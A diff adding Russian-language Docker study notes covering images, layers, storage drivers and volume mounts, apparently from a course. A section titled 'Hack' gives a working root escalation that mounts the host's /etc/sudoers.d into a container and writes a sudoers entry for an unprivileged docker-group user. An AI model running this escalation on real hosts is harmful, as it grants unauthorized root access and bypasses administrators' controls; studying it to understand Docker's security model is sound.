@@ -65,3 +65,77 @@ docker run --rm --name stepik-task -it ubuntu:14.04
 
 Ключ --name задает имя создаваемому контейнеру, а ключ --rm указывает на то, что после завершения работы контейнер будет удален
 ```
+
+## Стянуть образ
+```
+docker pull ubuntu:15.04
+```
+
+## Посмотреть совокупность слоёв образа
+```
+docker history ubuntu:15.04
+```
+```
+Слои образа только для чтения, слои контейнера как для чтения, так и для записи
+layered-file-system работает по принципу copy-on-write (копирование при записи - копирует файл перед изменением)
+хранит в слоях
+
+```
+
+[Images and Layers](https://docs.docker.com/engine/userguide/storagedriver/imagesandcontainers/#images-and-layers)
+
+## view the approximate size of a running container
+```
+docker ps -s
+```
+
+## Info about implementation storage driver
+```
+docker info
+```
+
+## Удалить все контейнеры кроме тех, который оканчиваются на '_data':
+```
+docker rm $(docker ps -a | grep -v "_data" | awk 'NR>1 {print $1}')
+```
+
+## Монтирование директорий
+```
+Для хранения персистентных данных могут использоваться директории хоста. Для того, чтобы примонтировать директорию необходимо добавить ключ -v, например:
+
+docker run --rm -it -v /home:/home ubuntu:14.04
+
+Первый аргумент – откуда происходит монтирование, второй – куда. В приведенном примере директория /home доступна из контейнера.
+
+Помните, что возможность монтировать любые директории хоста дает пользователю, запускающему Docker-контейнеры, неограниченные полномочия на хосте!
+```
+```
+Docker контейнер - один или несколько линукс процессов, заущенных в изолированном окружении
+```
+## Union filesystem
+
+
+## Примонтировать файл вместо директории (вместо дев-нула)
+```
+sudo docker run --rm -it -v /home/stepik/message:/dev/null parseq/stepik-mount-files
+```
+
+## Hack
+```bash
+sudo su
+adduser regular
+usermod -a -G docker regular
+su regular
+sudo su
+# regular is not in the sudoer file. This incident will be reported.
+
+# And now... magic!
+docker run --rm -it -v /etc/sudoers.d:/etc/sudoers.d ubuntu:16.04
+echo "regular ALL=(ALL) ALL" > helloroot
+chmod 0440 helloroot
+mv helloroot /etc/sudoers.d/
+exit
+sudo su
+# YEAH!
+```
+Для хранения данных можно использовать [data volumes](https://docs.docker.com/engine/admin/volumes/volumes/), фактически, файлы в этом случае также хранятся в директориях хоста, но Docker определяет путь хранения самостоятельно. Как и в случае с монтированием директорий хоста, файлы и директории в data volumes сохраняются, даже если контейнер, который их использует, был удален.
